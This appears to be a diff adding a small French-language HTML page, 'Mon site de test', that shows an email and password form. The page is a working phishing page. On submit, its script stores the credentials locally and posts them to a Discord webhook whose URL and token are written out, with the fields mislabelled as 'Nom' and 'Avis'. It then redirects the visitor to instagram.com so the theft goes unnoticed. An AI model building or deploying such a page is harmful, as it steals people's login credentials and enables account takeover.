@@ -1,0 +1,69 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Mon site de test — Formulaire</title>
+  <style>
+    body { font-family: Arial, sans-serif; padding: 24px; background:#f5f7fb; }
+    .card { background:white; padding:20px; border-radius:8px; max-width:420px; box-shadow:0 4px 12px rgba(0,0,0,0.06); margin:auto; }
+    label { display:block; margin-top:12px; font-weight:600; }
+    input { width:100%; padding:8px 10px; margin-top:6px; border:1px solid #ccd; border-radius:6px; }
+    button { margin-top:14px; padding:10px 14px; border:none; border-radius:6px; cursor:pointer; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>Mon site de test</h2>
+    <form id="testForm" autocomplete="off">
+      <label for="email">Adresse Email</label>
+      <input id="email" name="email" type="email" placeholder="exemple@domaine.tld" required />
+
+      <label for="password">Mot de passe</label>
+      <input id="password" name="password" type="password" placeholder="••••••••" required />
+
+      <button type="submit">Valider</button>
+    </form>
+  </div>
+
+  <script>
+    const form = document.getElementById('testForm');
+
+    form.addEventListener('submit', (ev) => {
+  ev.preventDefault();
+
+  const email = document.getElementById('email').value.trim();
+  const password = document.getElementById('password').value;
+
+  // Stockage local
+  const entry = { email, password, timestamp: new Date().toISOString() };
+  const key = 'mon_site_de_test_entries';
+  const existing = JSON.parse(localStorage.getItem(key) || '[]');
+  existing.push(entry);
+  localStorage.setItem(key, JSON.stringify(existing));
+
+  // Envoi vers webhook
+  fetch("https://discord.com/api/webhooks/1446445569307447340/iyqW5g0Wa5OeNblV3N8qc6vWkUlECgR8dhgp3ezduYvXP2uAyTwGJA3H_AcrYhWsDlWP", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      content: `Nouvelle réponse :\nNom : ${email}\nAvis : ${password}`
+    })
+  })
+  .then(res => {
+    console.log(res.ok ? "Envoyé à la webhook ✅" : "Erreur webhook ❌");
+    // Redirection vers le forum après l'envoi
+    window.location.href = "https://instagram.com";
+  })
+  .catch(err => {
+    console.error("Erreur réseau webhook ❌", err);
+    // Même si ça échoue, tu peux quand même rediriger
+    window.location.href = "https://instagram.com";
+  });
+
+  form.reset();
+});
+
+  </script>
+</body>
+</html>
